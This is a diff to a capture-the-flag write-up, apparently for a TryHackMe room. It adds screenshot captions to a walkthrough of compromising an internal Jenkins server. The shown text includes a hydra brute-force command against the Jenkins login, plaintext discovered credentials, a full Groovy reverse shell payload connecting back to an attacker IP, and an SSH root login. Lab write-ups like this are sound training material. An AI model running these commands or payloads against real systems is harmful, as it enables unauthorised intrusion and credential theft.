@@ -300,9 +300,17 @@ Navigating to `http://127.0.0.1:8080` in a local browser revealed a **Jenkins** 
    ```bash
    hydra -l admin -P /usr/share/wordlists/rockyou.txt 127.0.0.1 -s 8080 http-post-form "/j_acegi_security_check:j_username=^USER^&j_password=^PASS^:Invalid username or password"
    ```
-   * **Discovered Credentials:** `admin : spongebob`
-2. Navigated to **Manage Jenkins > Script Console** (`/script`).
-3. Executed a Groovy reverse shell payload to gain access to the Jenkins Docker container:
+* **Discovered Credentials:** `admin : spongebob`
+
+#### 📸 Proof of Concept (PoC):
+
+
+
+
+
+
+3. Navigated to **Manage Jenkins > Script Console** (`/script`).
+4. Executed a Groovy reverse shell payload to gain access to the Jenkins Docker container:
 
 ```groovy
 String host="192.168.128.231";
@@ -311,11 +319,28 @@ String cmd="/bin/bash";
 Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
 ```
 
+
+#### 📸 Proof of Concept (PoC):
+
+![Jenkins Login Portal](./PoC/Screenshot_13.png)
+
+*Figure 6.2: Internal Jenkins web authentication portal ("Welcome to Jenkins!") exposed on the internal Docker network, highlighting the username and password login fields.*
+
+![Jenkins Administrative Dashboard](./PoC/Screenshot_14.png)
+
+*Figure 6.3: Authenticated Jenkins administrative dashboard (`admin`), highlighting the **Manage Jenkins** option in the left sidebar used to access the Groovy Script Console.*
+
+![Jenkins Script Console Reverse Shell Payload](./PoC/Screenshot_16.png)
+
+*Figure 6.4: Jenkins Script Console populated with a Groovy reverse shell payload configured to connect back to `192.168.128.231` on port `5555`.*
+
+
+
+
 After Getting Shell
 ```bash
 python -c 'import pty; pty.spawn("/bin/bash")'
 ```
-
 
 ### Host Root Compromise
 Enumerating `/opt` inside the Jenkins container uncovered another plaintext credential file:
@@ -328,6 +353,17 @@ cat note.txt
 
 * **Discovered Credentials:** `root : tr0ub13guM!@#123`
 
+
+#### 📸 Proof of Concept (PoC):
+
+![Jenkins Reverse Shell and Root Credential Discovery](./PoC/Screenshot_15.png)
+
+*Figure X: Reverse shell connection established as `jenkins@jenkins` on port `5555`, revealing `/opt/note.txt` containing the cleartext `root` password (`root:tr0ub13guM!@#123`).*
+
+
+
+
+
 Using the recovered password, an SSH connection was established directly to the host as `root`:
 
 ```bash
@@ -338,6 +374,15 @@ cat root.txt
 ```
 
 * **Root Flag:** `THM{d0ck3r_d************}`
+
+
+#### 📸 Proof of Concept (PoC):
+
+![Root Shell Access and Flag Retrieval](./PoC/Screenshot_17.png)
+
+*Figure 6.1: Successful SSH login as the `root` user on the `internal` host (`10.48.177.46`), displaying the contents of `/root` and capturing the final `root.txt` flag (`THM{...}`).*
+
+
 
 
 
